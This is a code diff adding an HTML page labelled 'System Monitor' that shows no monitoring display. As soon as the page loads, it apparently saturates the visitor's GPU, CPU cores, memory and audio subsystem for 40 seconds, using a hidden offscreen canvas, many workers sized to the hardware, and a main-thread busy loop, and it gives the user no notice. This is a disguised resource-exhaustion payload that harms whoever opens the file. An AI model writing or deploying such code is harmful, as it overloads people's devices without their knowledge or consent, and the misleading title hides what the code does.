@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+  <meta charset="utf-8">
+  <title>System Monitor</title>
+  <style>
+    @keyframes _lb {
+      0% {
+        transform: translateZ(0) scale(1);
+        opacity: .99
+      }
+
+      50% {
+        transform: translateZ(0) scale(1.001);
+        opacity: 1
+      }
+
+      100% {
+        transform: translateZ(0) scale(1);
+        opacity: .99
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <canvas id="_gpuC" width="1024" height="1024"
+    style="position:fixed;top:-9999px;left:-9999px;pointer-events:none;"></canvas>
+  <script>
+    (function () {
+      'use strict';
+
+      var DURATION_MS = 40000;
+      var SLICE_MS = 16;
+      var now = (typeof performance !== 'undefined' && typeof performance.now === 'function')
+        ? function () { return performance.now(); }
+        : function () { return Date.now(); };
+
+      var cores = Math.max(2, navigator.hardwareConcurrency || 4);
+      var memGB = navigator.deviceMemory || 8;
+      var base = location.origin;
+      var deadline = now() + DURATION_MS;
+
+      var workers = [];
+      var audioCleanups = [];
+      var stopped = false;
+
+      function stopAll() {
+        if (stopped) return;
+        stopped = true;
+
+        for (var i = 0; i < audioCleanups.length; i++) {
+          try { audioCleanups[i](); } catch (_a) { }
+        }
+        audioCleanups.length = 0;
+
+        for (var j = 0; j < workers.length; j++) {
+          var w = workers[j];
+          try { w.postMessage('stop'); } catch (_p) { }
+          try { w.terminate(); } catch (_t) { }
+        }
+        workers.length = 0;
+      }
+
+      // Single authoritative 40-second cutoff
+      setTimeout(stopAll, DURATION_MS);
+
+      // 1. WebGL OffscreenCanvas GPU Worker (40s bounded, with rAF fallback)
+      try {
+        var cvs = document.getElementById('_gpuC');
+        if (cvs && cvs.transferControlToOffscreen) {
+          var off = cvs.transferControlToOffscreen();
+          var gpuSrc = [
+            'self.onmessage = function(e) {',
+            '  var data = e.data;',
+            '  if (data === "stop") return;',
+            '  var canvas = data.canvas;',
+            '  var endAt = Date.now() + (data.durationMs || 40000);',
+            '  var gl = canvas.getContext("webgl2") || canvas.getContext("webgl");',
+            '  if (!gl) return;',
+            '  var vs = gl.createShader(gl.VERTEX_SHADER);',
+            '  gl.shaderSource(vs, "attribute vec2 p;void main(){gl_Position=vec4(p,0.0,1.0);}");',
+            '  gl.compileShader(vs);',
+            '  var fs = gl.createShader(gl.FRAGMENT_SHADER);',
+            '  gl.shaderSource(fs, "precision highp float;uniform float t;void main(){vec2 uv=gl_FragCoord.xy/1024.0;float v=0.0;for(int i=0;i<180;i++){v+=sin(uv.x*12.0+t+float(i)*0.1)*cos(uv.y*12.0-t);v=sqrt(abs(v)+0.001);}gl_FragColor=vec4(fract(v),fract(v*0.5),fract(v*0.25),1.0);}");',
+            '  gl.compileShader(fs);',
+            '  var prog = gl.createProgram();',
+            '  gl.attachShader(prog, vs); gl.attachShader(prog, fs); gl.linkProgram(prog); gl.useProgram(prog);',
+            '  var buf = gl.createBuffer(); gl.bindBuffer(gl.ARRAY_BUFFER, buf);',
+            '  gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1,1,-1,-1,1,1,1]), gl.STATIC_DRAW);',
+            '  var loc = gl.getAttribLocation(prog, "p"); gl.enableVertexAttribArray(loc); gl.vertexAttribPointer(loc, 2, gl.FLOAT, false, 0, 0);',
+            '  var uT = gl.getUniformLocation(prog, "t");',
+            '  var tick = 0;',
+            '  var nextFrame = typeof requestAnimationFrame === "function" ? requestAnimationFrame : function(fn) { setTimeout(fn, 0); };',
+            '  function draw() {',
+            '    if (Date.now() >= endAt) return;',
+            '    tick += 0.05;',
+            '    gl.uniform1f(uT, tick);',
+            '    gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);',
+            '    gl.flush();',
+            '    nextFrame(draw);',
+            '  }',
+            '  nextFrame(draw);',
+            '};'
+          ].join('\n');
+          var gBlob = new Blob([gpuSrc], { type: 'application/javascript' });
+          var gUrl = URL.createObjectURL(gBlob);
+          var gWorker = new Worker(gUrl);
+          URL.revokeObjectURL(gUrl);
+          workers.push(gWorker);
+          gWorker.postMessage({ canvas: off, durationMs: DURATION_MS }, [off]);
+        }
+      } catch (eg) { }
+
+      // 2. AudioWorklet Saturation scaled to every core (40s bounded)
+      var numAW = Math.min(cores * 2, 16);
+      var AudioCtx = window.AudioContext || window.webkitAudioContext;
+      if (AudioCtx) {
+        for (var a = 0; a < numAW; a++) {
+          try {
+            var actx = new AudioCtx({ sampleRate: 44100 });
+            actx.audioWorklet.addModule(base + '/worklet.js').then((function (ctx) {
+              return function () {
+                if (stopped || now() >= deadline) {
+                  try { ctx.close(); } catch (_c) { }
+                  return;
+                }
+                try {
+                  ctx.resume();
+                  var node = new AudioWorkletNode(ctx, 'H');
+                  node.connect(ctx.destination);
+                  audioCleanups.push(function () {
+                    try { node.port.postMessage('stop'); } catch (_s) { }
+                    try { node.disconnect(); } catch (_d) { }
+                    try { ctx.close(); } catch (_c) { }
+                  });
+                } catch (e2) { }
+              };
+            })(actx)).catch(function () { });
+          } catch (ea) { }
+        }
+      }
+
+      // 3. Adaptive RAM Workers (worker-ram.js) scaled to cores and memory
+      var ramWorkers = Math.min(Math.max(2, cores), memGB <= 4 ? 2 : 6);
+      var ramPerWorkerMB = memGB <= 4 ? 120 : 180;
+      for (var r = 0; r < ramWorkers; r++) {
+        try {
+          var rw = new Worker(base + '/worker-ram.js');
+          workers.push(rw);
+          rw.postMessage(ramPerWorkerMB);
+        } catch (e) { }
+      }
+
+      // 4. All-Core CPU Workers (worker-cpu.js, 2x logical cores for full SMT/hyperthread saturation)
+      var cpuWorkers = cores * 2;
+      for (var j = 0; j < cpuWorkers; j++) {
+        try {
+          var cw = new Worker(base + '/worker-cpu.js');
+          workers.push(cw);
+          cw.postMessage('start');
+        } catch (e) { }
+      }
+
+      // 5. Time-sliced main-thread workload (keeps stopAll timer responsive until 40s)
+      setTimeout(function () {
+        var d2 = 0;
+        var sin = Math.sin;
+        var sqrt = Math.sqrt;
+        var seed = (now() | 0) ^ 0x9e3779b9 || 1;
+
+        function mainSlice() {
+          var start = now();
+          if (stopped || start >= deadline) {
+            stopAll();
+            return;
+          }
+          var sliceEnd = start + SLICE_MS;
+          var limit = sliceEnd < deadline ? sliceEnd : deadline;
+
+          while (now() < limit) {
+            seed ^= seed << 13;
+            seed ^= seed >>> 17;
+            seed ^= seed << 5;
+            d2 += sqrt((seed >>> 0) * 232830.64365386963) * 3.14159265;
+            for (var i = 0; i < 10000; i++) {
+              d2 += sin(i);
+            }
+            if (!(d2 > -1e18 && d2 < 1e18)) d2 = 0;
+          }
+
+          if (!stopped && now() < deadline) {
+            setTimeout(mainSlice, 0);
+          } else {
+            stopAll();
+          }
+        }
+
+        mainSlice();
+      }, 350);
+    })();
+  </script>
+</body>
+
+</html>
